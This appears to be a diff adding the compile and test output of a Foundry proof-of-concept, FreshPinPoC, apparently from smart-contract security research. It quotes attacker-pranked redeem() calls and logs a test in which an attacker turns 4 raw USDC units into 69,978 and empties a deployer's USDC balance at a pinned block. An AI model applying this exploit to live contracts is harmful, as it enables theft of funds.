@@ -1,0 +1,64 @@
+Compiling 20 files with Solc 0.8.20
+Solc 0.8.20 finished in 1.61s
+Compiler run successful with warnings:
+Warning (9302): Return value of low-level calls not used.
+  --> test/FreshPinPoC.t.sol:86:48:
+   |
+86 |         vm.prank(ATTACKER); vm.expectRevert(); RD1.call(abi.encodeWithSignature("redeem()"));
+   |                                                ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+
+Warning (9302): Return value of low-level calls not used.
+  --> test/FreshPinPoC.t.sol:87:48:
+   |
+87 |         vm.prank(ATTACKER); vm.expectRevert(); RD2.call(abi.encodeWithSignature("redeem()"));
+   |                                                ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+
+Warning (9302): Return value of low-level calls not used.
+  --> test/FreshPinPoC.t.sol:88:48:
+   |
+88 |         vm.prank(ATTACKER); vm.expectRevert(); RD3.call(abi.encodeWithSignature("redeem()"));
+   |                                                ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+
+Warning (9302): Return value of low-level calls not used.
+   --> test/FreshPinPoC.t.sol:100:9:
+    |
+100 |         RD4.call(abi.encodeWithSignature("redeem()"));
+    |         ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+
+Warning (2018): Function state mutability can be restricted to view
+  --> test/FreshPinPoC.t.sol:28:5:
+   |
+28 |     function setUp() public {
+   |     ^ (Relevant source part starts here and spans across multiple lines).
+
+
+Ran 3 tests for test/FreshPinPoC.t.sol:FreshPinPoC
+[PASS] test_fresh_exploit_max() (gas: 594960)
+Logs:
+  pin_block: 231435955
+  usdc_reserve_raw: 78806
+  empyr_reserve_raw: 1211775817488
+  deployer_usdc_before: 69978
+  allowance_before: 999107354379646
+  rd4_slot4: 1400142262470753400
+  min_usdc_in_for_49979921: 4
+  empyr_bought_raw: 49979921
+  attacker_start_usdc_raw: 4
+  attacker_end_usdc_raw: 69978
+  attacker_profit_before_gas_raw: 69974
+  deployer_usdc_after: 0
+  poc_internal_gas_used: 289834
+  estimated_4tx_gas: 373834
+  locked_usdc_unchanged: 915000000
+
+[PASS] test_negative_controls() (gas: 469764)
+Logs:
+  controls: RD1/RD2 disabled and RD3 zero-burn all revert
+
+[PASS] test_overcap_reverts() (gas: 471553)
+Logs:
+  overcap_control: 49,979,922 EMPYR redeem reverts (payout 69,979 > balance 69,978)
+
+Suite result: ok. 3 passed; 0 failed; 0 skipped; finished in 326.39ms (633.16ms CPU time)
+
+Ran 1 test suite in 326.98ms (326.39ms CPU time): 3 tests passed, 0 failed, 0 skipped (3 total tests)
